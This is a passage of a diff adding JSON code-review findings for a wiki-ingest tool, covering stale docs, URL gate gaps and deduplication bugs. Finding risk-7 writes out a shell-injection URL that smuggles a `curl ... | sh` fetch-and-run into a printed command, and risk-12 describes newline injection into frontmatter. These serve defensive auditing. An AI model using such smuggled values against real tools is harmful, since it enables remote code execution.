+      "text": "[nit] Instruction texts still test the type line alone: `agents/wiki-ingester/AGENT.md:81`, `skills/wiki-update/SKILL.md:25`, `skills/wiki-cycle/SKILL.md:108`, `skills/wiki-update/fetchers.md:60` (\"... no `type: github-repo` ...\"). Intent (`scripts/_repo_raw.py:30-31`): \"A hand-made raw with the type line alone is no repo raw.\" Affected: a type-only raw is filed by these instructions, then refused by the script (exit 2). Fix: \"lacks the fetcher's marks (`type: github-repo`, `commit:`, `## Size summary`)\". Sibling sites of triage item 4.",
+      "file": "agents/wiki-ingester/AGENT.md",
+      "line": 81,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "ba503321a551e39c6a7fe7dbf3ea906bf74dfc0f69fdd4d5378005551ff3bcba",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "ba503321a551e39c6a7fe7dbf3ea906bf74dfc0f69fdd4d5378005551ff3bcba"
+        }
+      ]
+    },
+    "spec-28": {
+      "axis": "spec",
+      "severity": "nit",
+      "text": "[nit] `.do-code-change/244-repo-ingest-code-check/plan.md:38,40` \u2014 stale intent: no control-character rule, and left-out reasons given as \"`over cap | binary`\" while the code adds `UNSAFE_PATH = \"control character in the path\"` (`scripts/wiki-fetch-repo.py:71`). Fix: amend plan lines 38 and 40.",
+      "file": ".do-code-change/244-repo-ingest-code-check/plan.md",
+      "line": 38,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "34a6771d08c7e0b9682666fd77b2e1394e4a5d8ae9abaee738390e821fc82d30",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "34a6771d08c7e0b9682666fd77b2e1394e4a5d8ae9abaee738390e821fc82d30"
+        }
+      ]
+    },
+    "spec-29": {
+      "axis": "spec",
+      "severity": "nit",
+      "text": "[nit] Stale comments and docstrings for the new guards: `scripts/_repo_raw.py:49` (`AmbiguousRaw` says only \"occurs more than once\"), `_repo_raw.py:101-103` (trim docstring: no count mismatch, no marks), `scripts/wiki-update.py:970-971` (\"filed only from a raw wiki-fetch-repo.py made (`type:`\"); sibling `tests/scripts/test_repo_raw.py:78` `sections()` still filters the decoy line. Fix: update the three texts; make the helper unfiltered or label it.",
+      "file": "scripts/_repo_raw.py",
+      "line": 49,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "2bf909302949aceb11d73cee93ed6fa5557b2b883b6d639d108cbf0dd57aecba",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "2bf909302949aceb11d73cee93ed6fa5557b2b883b6d639d108cbf0dd57aecba"
+        }
+      ]
+    },
+    "spec-30": {
+      "axis": "spec",
+      "severity": "nit",
+      "text": "[nit] [eval-case-writer] `tests/skills/wiki-cycle/check.py` `_check_repo_unsure` hard-codes `[\"compactor.py\", \"windows.py\", \"pyproject.toml\"]`; the fixture folder also holds `scratchpad_compactor/__init__.py` (Glob), and the wiki-update check scans the folder (`_repo_code_names`). Fix: build the list from the fixture folder.",
+      "file": "tests/skills/wiki-cycle/check.py",
+      "line": null,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "9fae7a669bac944d60ef333f94a8ae5db1dc6b9e836ba9e84d0d29a94176cd51",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "9fae7a669bac944d60ef333f94a8ae5db1dc6b9e836ba9e84d0d29a94176cd51"
+        }
+      ]
+    },
+    "risk-7": {
+      "axis": "risk",
+      "severity": "important",
+      "text": "[important] `scripts/wiki-update.py:938-941` \u2014 `repo_fetcher_hint` prints a command whose URL is untrusted text: `shown = url if github_repo_url(url) else f\"https://github.com/{owner_repo[0]}/{owner_repo[1]}\"` then `command = f\"  wiki-fetch-repo.py --topic {topic} --url {shown} --ingested-by <who>\"`. The query part of a URL is unchecked (`GITHUB_REPO_PATH` matches the path only) and owner/repo accept `[^/\\s]+`, so `;`, `|`, `$` pass. Scenario: `--source-url 'https://github.com/o/r?a=;curl${IFS}x|sh;#'` is refused and the printed line runs `curl` if the session copies it; the `#` comments out `--ingested-by`. The raw-URL branch is pre-existing (the removed line printed `{url}`); the owner/repo branch is new. Exploitability: medium (needs a session to run the printed line). Fix: print `https://github.com/{owner}/{repo}` only when both parts match `[A-Za-z0-9._-]+`, else refuse with no command.",
+      "file": "scripts/wiki-update.py",
+      "line": 938,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "a5c9bac091fdf06bd2cd601b639db628bd8e63b5455de8fa2873a6d81d05eb6a",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "a5c9bac091fdf06bd2cd601b639db628bd8e63b5455de8fa2873a6d81d05eb6a"
+        }
+      ]
+    },
+    "risk-8": {
+      "axis": "risk",
+      "severity": "important",
+      "text": "[important] `scripts/_source_identity.py:63`, `scripts/wiki-update.py:1014` \u2014 a trailing-dot repo link now passes the gate and is stored as given. `source_key` (lines 115-116) keeps the dot, and `find_existing_by_url` compares by `source_key` (lines 613-618): a canonical `--source-url https://github.com/o/r` after an entry stored `https://github.com./o/r` is not deduplicated. Fix: the fetcher and `add_to_wiki` write the canonical link, and `source_key` drops a trailing dot on the host.",
+      "file": "scripts/_source_identity.py",
+      "line": 63,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "2e39e4e05f08df9d083397c004b0295e687460631fa5e7c077a639d32bc02d84",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "2e39e4e05f08df9d083397c004b0295e687460631fa5e7c077a639d32bc02d84"
+        }
+      ]
+    },
+    "risk-9": {
+      "axis": "risk",
+      "severity": "important",
+      "text": "[important] `scripts/_source_identity.py:73` \u2014 `GITHUB_BARE_HOST_LINK = re.compile(r\"^(?:www\\.)?github\\.com\\.?/\", re.I)` does not match `//github.com/o/r`, `github.com:443/o/r`, `https:/github.com/o/r` or `git://...`, so the gate passes them (same root as the Spec lens's missed-forms finding; pre-existing for the old `github_repo_url`, which also returned None). Fix: strip a leading `//`, an optional scheme and a port before the host test; add tests.",
+      "file": "scripts/_source_identity.py",
+      "line": 73,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "2e39e4e05f08df9d083397c004b0295e687460631fa5e7c077a639d32bc02d84",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "2e39e4e05f08df9d083397c004b0295e687460631fa5e7c077a639d32bc02d84"
+        }
+      ]
+    },
+    "risk-10": {
+      "axis": "risk",
+      "severity": "suggestion",
+      "text": "[suggestion] `scripts/wiki-fetch-repo.py:258,239` \u2014 prose files are read by path (`git show HEAD:{f.as_posix()}`) from a list decoded with `errors=\"replace\"`. A non-UTF-8 `.md` name becomes a U+FFFD path that `git show` cannot find, so the whole fetch exits 3; two names that decode alike read one object, and the second `## File:` heading makes `split_sections` raise `AmbiguousRaw` (fails closed). Pre-existing; the code path reads by oid (`read_code`, line 150). Fix: read prose by oid too, and treat U+FFFD or non-UTF-8 names as unsafe like the control-character filter.",
+      "file": "scripts/wiki-fetch-repo.py",
+      "line": 258,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "583356fec12b081900a5fad1efa1008ea460421123382d7124c6e4e467d66f4b",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "583356fec12b081900a5fad1efa1008ea460421123382d7124c6e4e467d66f4b"
+        }
+      ]
+    },
+    "risk-11": {
+      "axis": "risk",
+      "severity": "suggestion",
+      "text": "[suggestion] `scripts/wiki-update.py:979`, `scripts/_repo_raw.py:38` \u2014 the gate checks that the raw is a repo raw but not that its `repo:` matches `repo_link`, so a raw for repo B can be cited by an entry for repo A. Pre-existing (the old check tested `type` only). Fix: compare `repo:` with the link's owner/repo.",
+      "file": "scripts/wiki-update.py",
+      "line": 979,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "a0f49682c8356348b40322ba7547b29c77cd3b8bf8128a973c28da5fa6ea95e9",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "a0f49682c8356348b40322ba7547b29c77cd3b8bf8128a973c28da5fa6ea95e9"
+        }
+      ]
+    },
+    "risk-12": {
+      "axis": "risk",
+      "severity": "suggestion",
+      "text": "[suggestion] `scripts/wiki-fetch-repo.py:283` \u2014 `source_url: {url.strip()}` keeps interior control characters, so a literal newline in `--url` (inside the query, which `github_repo_url` ignores) adds a frontmatter line. Needs a literal newline in argv; exploitability low. Fix: refuse a `--url` containing `CONTROL_CHARS`, exit 2.",
+      "file": "scripts/wiki-fetch-repo.py",
+      "line": 283,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "583356fec12b081900a5fad1efa1008ea460421123382d7124c6e4e467d66f4b",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "583356fec12b081900a5fad1efa1008ea460421123382d7124c6e4e467d66f4b"
+        }
+      ]
+    },
+    "risk-13": {
+      "axis": "risk",
+      "severity": "nit",
+      "text": "[nit] `scripts/_source_identity.py:63` \u2014 `rstrip(\".\")` accepts `github.com..` while the bare-form regex allows one dot. Stricter only; the fetch uses the canonical host.",
+      "file": "scripts/_source_identity.py",
+      "line": 63,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "2e39e4e05f08df9d083397c004b0295e687460631fa5e7c077a639d32bc02d84",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "2e39e4e05f08df9d083397c004b0295e687460631fa5e7c077a639d32bc02d84"
         }
       ]
     }
